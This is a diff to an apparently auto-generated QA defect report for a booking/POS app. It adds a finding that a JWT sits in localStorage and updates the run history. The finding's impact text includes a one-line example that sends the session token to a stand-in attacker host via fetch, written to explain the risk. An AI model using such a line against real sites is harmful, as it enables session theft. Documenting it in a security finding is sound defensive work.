@@ -3602,11 +3602,27 @@
     "expected": "A 9% GST rate split as CGST + SGST (intra-state) should halve the rate between the two: CGST 4.5% + SGST 4.5% = 9% total. For a ₹150.00 taxable value that's CGST ₹6.75 + SGST ₹6.75 = ₹13.50 total tax, for a grand total of ₹163.50 — matching exactly how the public booking wizard's own Review & Pay step computes it for the same 9%/intra-state configuration (confirmed live, see DEF-016).",
     "actual": "The printed receipt shows CGST: Rs. 13.50 AND SGST: Rs. 13.50 (each independently equal to the full 9% rate, not half of it) on a ₹150.00 taxable value, for a TOTAL of Rs. 177.00 — effectively charging 18% GST instead of 9%. The Counter device appears to apply the full configured GST Rate to both CGST and SGST independently instead of splitting it in half between them.",
     "impact": "Every cash sale at a Counter device overcharges the customer by a full extra 9 percentage points of GST versus the configured rate (here, ₹13.50 extra on a single ₹150 ticket) and the business is collecting/reporting double the correct tax on every counter sale — a real financial overcharge and a GST compliance risk, not just a display issue. Counter is not yet wired into this automation suite (no real device credentials provided — see HANDOFF.md), so this is reported from direct evidence (the printed receipt) rather than an automated test; it should be prioritized for manual verification against the live POS device."
+  },
+  {
+    "id": "DEF-018",
+    "title": "Access token (JWT) is stored in localStorage rather than an httpOnly cookie",
+    "module": "Authentication (session/token handling)",
+    "linkedTests": [],
+    "severity": "Major",
+    "priority": "Medium",
+    "status": "Open",
+    "steps": [
+      "Log in as any role (Super Admin or Sub Admin confirmed)",
+      "Open DevTools > Application > Local Storage for the app's origin, or run localStorage.getItem('ttdc_token') in the console"
+    ],
+    "expected": "An authentication token should not be readable by JavaScript running on the page at all — the standard mitigation is an httpOnly cookie (set and read only by the server, invisible to document.cookie and to localStorage/sessionStorage APIs), so that even a successful XSS injection can't exfiltrate a live session.",
+    "actual": "The JWT access token is stored in plain localStorage under the key 'ttdc_token' (confirmed live for both Super Admin and Sub Admin sessions), fully readable by any JavaScript executing on the page — including injected/third-party script, if any XSS vector ever exists elsewhere in the app.",
+    "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts."
   }
 ]
 </script>
 
-<script id="history-data" type="application/json">[{"timestamp":"2026-12-11T00:05:14+05:30","commit":"d6898eb","label":"Add a separate QA report for the dev environment","total":103,"pass":100,"fail":2,"blocked":1,"defects":11},{"timestamp":"2026-12-11T00:44:28+05:30","commit":"7f7f165","label":"Add full Sub Admin module coverage, fold into dev report","total":142,"pass":139,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T01:17:44+05:30","commit":"923ccfa","label":"Expand Sub Admin Events/Employees to full test-count parity","total":181,"pass":178,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T09:10:09+05:30","commit":"c896f47","label":"Add public customer booking site coverage; find 3 new event-lifecycle defects","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T10:28:43+05:30","commit":"759fbb3","label":"Regenerate dev QA report from a fresh full-suite run","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T12:56:02+05:30","commit":"5fd17a7","label":"Log GST split-calculation bugs on the Counter POS device and public booking UI","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T17:17:40+05:30","commit":"16651a6","label":"Make defect Status and Dev Note editable in-browser, with export buttons","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T18:28:25+05:30","commit":"57d6c56","label":"Add a Today vs Yesterday comparison card to the Summary sheet","total":189,"pass":186,"fail":2,"blocked":1,"defects":17}]</script>
+<script id="history-data" type="application/json">[{"timestamp":"2026-12-11T00:05:14+05:30","commit":"d6898eb","label":"Add a separate QA report for the dev environment","total":103,"pass":100,"fail":2,"blocked":1,"defects":11},{"timestamp":"2026-12-11T00:44:28+05:30","commit":"7f7f165","label":"Add full Sub Admin module coverage, fold into dev report","total":142,"pass":139,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T01:17:44+05:30","commit":"923ccfa","label":"Expand Sub Admin Events/Employees to full test-count parity","total":181,"pass":178,"fail":2,"blocked":1,"defects":12},{"timestamp":"2026-12-11T09:10:09+05:30","commit":"c896f47","label":"Add public customer booking site coverage; find 3 new event-lifecycle defects","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T10:28:43+05:30","commit":"759fbb3","label":"Regenerate dev QA report from a fresh full-suite run","total":189,"pass":186,"fail":2,"blocked":1,"defects":15},{"timestamp":"2026-12-11T12:56:02+05:30","commit":"5fd17a7","label":"Log GST split-calculation bugs on the Counter POS device and public booking UI","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T17:17:40+05:30","commit":"16651a6","label":"Make defect Status and Dev Note editable in-browser, with export buttons","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-11T18:28:25+05:30","commit":"57d6c56","label":"Add a Today vs Yesterday comparison card to the Summary sheet","total":189,"pass":186,"fail":2,"blocked":1,"defects":17},{"timestamp":"2026-12-14T13:23:51+05:30","commit":"2162bc9","label":"Add UI-level RBAC test suite (tests/rbac/)","total":189,"pass":186,"fail":2,"blocked":1,"defects":18}]</script>
 
 <script>
 (function () {
@@ -3614,7 +3630,7 @@
   const DEFECTS = JSON.parse(document.getElementById('defects-data').textContent);
   const HISTORY = JSON.parse(document.getElementById('history-data').textContent);
 
-  document.getElementById('exec-date').textContent = '11 Dec 2026';
+  document.getElementById('exec-date').textContent = '14 Dec 2026';
 
   // ---------- sheet switching ----------
   function showSheet(name, opts) {
